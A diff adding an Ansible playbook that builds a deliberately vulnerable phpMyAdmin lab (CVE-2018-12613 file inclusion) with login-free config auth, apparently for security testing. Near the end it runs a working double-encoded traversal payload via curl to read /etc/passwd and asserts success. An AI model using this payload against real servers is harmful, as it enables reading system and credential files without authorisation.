@@ -1,0 +1,219 @@
+---
+# Native (no-Docker) deploy of the intentionally vulnerable phpMyAdmin
+# {{ phpmyadmin_version }} (LFI via the index.php `target` parameter, CVE-2018-12613).
+# Native equivalent of Vulhub's phpmyadmin/CVE-2018-12613 container: PHP + Apache
+# (mod_php) serving phpMyAdmin in 'config' auth mode, backed by the distro's MariaDB
+# (Vulhub uses mysql:5.5 — the DB is only there so config-mode auto-connect succeeds;
+# the flaw is entirely in phpMyAdmin's PHP, so the DB engine/version does not matter).
+#
+# The bug: index.php includes $_REQUEST['target'] after a whitelist check that
+# Core::checkPageValidity bypasses when the value contains an encoded `?` (%253f ->
+# %3f -> ?), so `db_sql.php%253f/../../../etc/passwd` passes the check but include
+# still resolves the traversal. Introduced in 4.8.0, fixed in 4.8.2.
+
+# ---------------------------------------------------------------------------
+# PHP toolchain (old PHP comes from the ondrej/php PPA, not Ubuntu's repos)
+# ---------------------------------------------------------------------------
+- name: Install prerequisites for the ondrej/php PPA
+  become: true
+  ansible.builtin.apt:
+    name:
+      - software-properties-common
+      - ca-certificates
+      - curl
+    state: present
+    update_cache: true
+
+- name: Add the ondrej/php PPA (provides PHP {{ php_version }} on modern Ubuntu)
+  become: true
+  ansible.builtin.command:
+    cmd: add-apt-repository -y ppa:ondrej/php
+  register: ppa_add
+  changed_when: >-
+    'already' not in (ppa_add.stdout | lower)
+    and 'nothing to do' not in (ppa_add.stdout | lower)
+
+- name: Install Apache + PHP {{ php_version }} (mod_php) and the extensions phpMyAdmin needs
+  become: true
+  ansible.builtin.apt:
+    name:
+      - apache2
+      - "libapache2-mod-php{{ php_version }}"
+      - "php{{ php_version }}"
+      - "php{{ php_version }}-cli"
+      - "php{{ php_version }}-mysql"
+      - "php{{ php_version }}-mbstring"
+      - "php{{ php_version }}-xml"
+      - "php{{ php_version }}-curl"
+      - "php{{ php_version }}-zip"
+      - "php{{ php_version }}-gd"
+      - "php{{ php_version }}-bz2"
+    state: present
+    update_cache: true
+
+# ---------------------------------------------------------------------------
+# Backing database (distro MariaDB) — phpMyAdmin's config-mode auto-connect must
+# succeed or common.inc.php aborts before the vulnerable include is reached.
+# ---------------------------------------------------------------------------
+- name: Install MariaDB server
+  become: true
+  ansible.builtin.apt:
+    name: mariadb-server
+    state: present
+    update_cache: true
+
+- name: Ensure MariaDB is started and enabled
+  become: true
+  ansible.builtin.systemd:
+    name: mariadb
+    state: started
+    enabled: true
+
+# Root uses unix_socket auth by default, so `sudo mysql` needs no password. Create
+# the db + user phpMyAdmin connects as over TCP (matches config.inc.php).
+- name: Create the phpMyAdmin database and login user
+  become: true
+  ansible.builtin.command:
+    cmd: >-
+      mysql -e "CREATE DATABASE IF NOT EXISTS {{ db_name }};
+      CREATE USER IF NOT EXISTS '{{ db_user }}'@'127.0.0.1' IDENTIFIED BY '{{ db_password }}';
+      CREATE USER IF NOT EXISTS '{{ db_user }}'@'localhost' IDENTIFIED BY '{{ db_password }}';
+      GRANT ALL PRIVILEGES ON {{ db_name }}.* TO '{{ db_user }}'@'127.0.0.1';
+      GRANT ALL PRIVILEGES ON {{ db_name }}.* TO '{{ db_user }}'@'localhost';
+      FLUSH PRIVILEGES;"
+  changed_when: true
+
+# ---------------------------------------------------------------------------
+# phpMyAdmin {{ phpmyadmin_version }} application (pinned vulnerable release)
+# ---------------------------------------------------------------------------
+- name: Create the phpMyAdmin docroot
+  become: true
+  ansible.builtin.file:
+    path: "{{ app_dir }}"
+    state: directory
+    owner: www-data
+    group: www-data
+    mode: "0755"
+
+- name: Download and unpack phpMyAdmin {{ phpmyadmin_version }} into the docroot
+  become: true
+  ansible.builtin.unarchive:
+    src: "{{ phpmyadmin_src_base }}/{{ phpmyadmin_version }}/phpMyAdmin-{{ phpmyadmin_version }}-all-languages.tar.gz"
+    dest: "{{ app_dir }}"
+    remote_src: true
+    # Drop the phpMyAdmin-<ver>-all-languages/ top folder so files land in app_dir.
+    extra_opts:
+      - "--strip-components=1"
+    creates: "{{ app_dir }}/index.php"
+
+- name: Install the vulnerable-site config (auth_type=config, no login page)
+  become: true
+  ansible.builtin.template:
+    src: config.inc.php.j2
+    dest: "{{ app_dir }}/config.inc.php"
+    owner: www-data
+    group: www-data
+    mode: "0644"
+
+- name: Give the web server ownership of the app
+  become: true
+  ansible.builtin.file:
+    path: "{{ app_dir }}"
+    state: directory
+    owner: www-data
+    group: www-data
+    recurse: true
+
+# Confirm we actually laid down the VULNERABLE release, not a patched one. phpMyAdmin
+# ships a RELEASE-DATE-<version> marker file at its root.
+- name: Assert the installed phpMyAdmin is the pinned vulnerable version
+  become: true
+  ansible.builtin.stat:
+    path: "{{ app_dir }}/RELEASE-DATE-{{ phpmyadmin_version }}"
+  register: pma_release_marker
+
+- name: Fail if the vulnerable phpMyAdmin version is not present
+  ansible.builtin.assert:
+    that:
+      - pma_release_marker.stat.exists
+    fail_msg: >-
+      Expected phpMyAdmin {{ phpmyadmin_version }} (RELEASE-DATE marker missing). The LFI
+      is only present in 4.8.0-4.8.1 (fixed in 4.8.2); a different version is not exploitable.
+
+# ---------------------------------------------------------------------------
+# Apache vhost on {{ listen_port }} pointing at the phpMyAdmin docroot
+# ---------------------------------------------------------------------------
+- name: Install the vulnerable-site vhost
+  become: true
+  ansible.builtin.template:
+    src: phpmyadmin-vuln.conf.j2
+    dest: "/etc/apache2/sites-available/{{ site_name }}.conf"
+    mode: "0644"
+  notify: restart apache2
+
+- name: Enable mod_php {{ php_version }}
+  become: true
+  ansible.builtin.command:
+    cmd: "a2enmod php{{ php_version }}"
+  register: a2enmod_out
+  changed_when: "'Enabling' in a2enmod_out.stdout"
+  notify: restart apache2
+
+- name: Disable the default site so our vhost owns :{{ listen_port }} cleanly
+  become: true
+  ansible.builtin.command:
+    cmd: a2dissite 000-default
+  register: a2dissite_out
+  changed_when: "'Disabling' in a2dissite_out.stdout"
+  notify: restart apache2
+
+- name: Enable the vulnerable site
+  become: true
+  ansible.builtin.command:
+    cmd: "a2ensite {{ site_name }}"
+  register: a2ensite_out
+  changed_when: "'Enabling' in a2ensite_out.stdout"
+  notify: restart apache2
+
+- name: Ensure apache2 is started and enabled
+  become: true
+  ansible.builtin.systemd:
+    name: apache2
+    state: started
+    enabled: true
+
+# Apply the vhost/module changes now so the verification below hits the live config.
+- name: Apply pending Apache restarts before verifying
+  ansible.builtin.meta: flush_handlers
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: prove the LFI is live at deploy time (fail loudly if not).
+# Mirrors the self-verification pattern in the other native roles. The %253f double
+# -encodes `?` so checkPageValidity's whitelist passes but include still traverses.
+# ---------------------------------------------------------------------------
+- name: Exploit locally via the target-parameter LFI to read /etc/passwd (ground-truth proof)
+  become: true
+  ansible.builtin.command:
+    cmd: >-
+      curl -s --max-time 20
+      "http://127.0.0.1:{{ listen_port }}/index.php?target=db_sql.php%253f/../../../../../../../../etc/passwd"
+  register: pma_lfi_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the LFI returned /etc/passwd contents (root:x:0:0)
+  ansible.builtin.assert:
+    that:
+      - "'root:x:0:0' in pma_lfi_check.stdout"
+    success_msg: >-
+      Confirmed: phpMyAdmin {{ phpmyadmin_version }} LFI is live on :{{ listen_port }}
+      (target-parameter traversal read /etc/passwd).
+    fail_msg: >-
+      Expected `root:x:0:0` from the target-parameter LFI but did not get it. The DB
+      connection may be failing (config-mode auto-connect must succeed first), the PHP
+      version may be too new (8.x breaks phpMyAdmin 4.8.1), or the version drifted off
+      4.8.0-4.8.1 (patched at 4.8.2).
+
+- name: Show the LFI proof for the operator
+  ansible.builtin.debug:
+    var: pma_lfi_check.stdout_lines
